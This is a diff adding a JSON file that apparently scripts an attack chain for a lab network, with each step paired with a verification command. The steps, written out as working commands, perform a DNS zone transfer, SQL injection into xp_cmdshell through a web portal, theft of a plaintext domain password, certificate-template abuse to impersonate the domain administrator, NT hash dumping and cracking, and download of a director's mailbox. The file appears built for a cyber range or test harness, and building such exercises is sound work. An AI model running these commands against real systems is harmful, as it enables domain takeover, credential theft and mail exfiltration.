@@ -1,0 +1,77 @@
+{
+  "steps": [
+    {
+      "title": "Discovery: ask the public DNS server for its whole zone",
+      "on_node": "kali",
+      "command": "dig +noall +answer axfr northtel.example @DNS01 | tee /tmp/zone.txt",
+      "verify": {
+        "kind": "exec",
+        "on_node": "kali",
+        "command": "for n in www mail iis01 mssql01 ca01 dc01; do grep -q \"^$n\\.northtel\\.example\" /tmp/zone.txt || exit 1; done"
+      }
+    },
+    {
+      "title": "Way in: run a command on the database server through the portal's search",
+      "on_node": "kali",
+      "command": "cat > /tmp/portal-run.sh <<'SH'\ncurl -s -m 100 -G --data-urlencode \"number=x'; EXEC master..xp_cmdshell '$1'--\" http://fw01/customer.aspx\nSH\nbash /tmp/portal-run.sh 'whoami & hostname' | tee /tmp/first.txt",
+      "verify": {
+        "kind": "exec",
+        "on_node": "kali",
+        "command": "grep -qi 'mssqlserver' /tmp/first.txt && grep -qiw 'MSSQL01' /tmp/first.txt"
+      }
+    },
+    {
+      "title": "Gaining rights: read the password in the billing team's export script",
+      "on_node": "kali",
+      "command": "bash /tmp/portal-run.sh 'type C:\\Billing\\export.cmd' | tee /tmp/export.txt",
+      "verify": {
+        "kind": "exec",
+        "on_node": "kali",
+        "command": "grep -q 'DOMAIN_PASSWORD=Bill-Export-44' /tmp/export.txt"
+      }
+    },
+    {
+      "title": "Gaining rights: get a certificate in the administrator's name",
+      "on_node": "kali",
+      "command": "cd /tmp && rm -f administrator.pfx; SID=$(impacket-lookupsid 'labforge.local/svc-billing:Bill-Export-44@DC01' 0 | grep -oE 'S-1-5-21-[0-9]+-[0-9]+-[0-9]+' | head -1); certipy-ad req -u svc-billing@labforge.local -p Bill-Export-44 -dc-ip $(getent hosts DC01 | awk '{print $1; exit}') -target CA01.labforge.local -target-ip \"$(getent hosts CA01 | awk '{print $1; exit}')\" -ca Northtel-CA -template NorthtelPartner -upn administrator@labforge.local -sid \"$SID-500\" -out administrator",
+      "verify": {
+        "kind": "exec",
+        "on_node": "kali",
+        "command": "[ -s /tmp/administrator.pfx ]"
+      }
+    },
+    {
+      "title": "Moving across: log in to the domain controller with it",
+      "on_node": "kali",
+      "command": "cd /tmp && certipy-ad auth -pfx administrator.pfx -dc-ip $(getent hosts DC01 | awk '{print $1; exit}') -username administrator -domain labforge.local | tee /tmp/admin.txt",
+      "verify": {
+        "kind": "exec",
+        "on_node": "kali",
+        "command": "grep -qE \"Got hash for 'administrator@labforge.local': [0-9a-f]{32}:[0-9a-f]{32}\" /tmp/admin.txt"
+      }
+    },
+    {
+      "title": "Moving across: copy the finance director's password hash and crack it",
+      "on_node": "kali",
+      "command": "cd /tmp && H=$(grep -oE '[0-9a-f]{32}:[0-9a-f]{32}' admin.txt | tail -1); impacket-secretsdump -just-dc-user dana.reid -just-dc-ntlm -hashes \"$H\" 'labforge.local/administrator@DC01' | grep '^dana.reid\\|\\\\dana.reid' > dana.hash; john --format=NT --wordlist=/usr/share/wordlists/rockyou.txt dana.hash; john --show --format=NT dana.hash | tee /tmp/dana.txt",
+      "verify": {
+        "kind": "exec",
+        "on_node": "kali",
+        "command": "grep -q 'dana.reid:Princess1:' /tmp/dana.txt"
+      }
+    },
+    {
+      "title": "Taking data: download the director's mailbox",
+      "on_node": "kali",
+      "command": "rm -f /tmp/mail.txt; for i in 1 2 3; do curl -s -m 30 -u \"dana.reid:$(cut -d: -f2 /tmp/dana.txt | head -1)\" \"imap://MAIL01/INBOX;UID=$i\" >> /tmp/mail.txt; done; grep Reference /tmp/mail.txt",
+      "verify": {
+        "kind": "exec",
+        "on_node": "kali",
+        "command": "grep -q LAB-ROAMING-5582 /tmp/mail.txt"
+      }
+    }
+  ],
+  "break": {
+    "stop": "MSSQL01"
+  }
+}
